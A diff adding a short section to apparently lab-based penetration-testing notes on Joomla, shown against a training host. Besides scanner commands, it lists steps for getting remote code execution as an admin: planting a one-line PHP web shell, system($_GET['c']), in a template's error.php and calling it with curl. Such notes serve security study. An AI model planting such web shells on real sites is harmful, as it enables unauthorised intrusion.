@@ -23,3 +23,11 @@ Tool
 droopescan scan joomla --url http://dev.inlanefreight.local/
 python2 joomlascan.py -u http://dev.inlanefreight.local
 ```
+# Leverage Template to RCE
+```
+1. login as admin
+2. select template
+3. modify php file such as error.php
+system($_GET['c']);
+4. access curl -s http://dev.inlanefreight.local/templates/protostar/error.php?c=id
+```
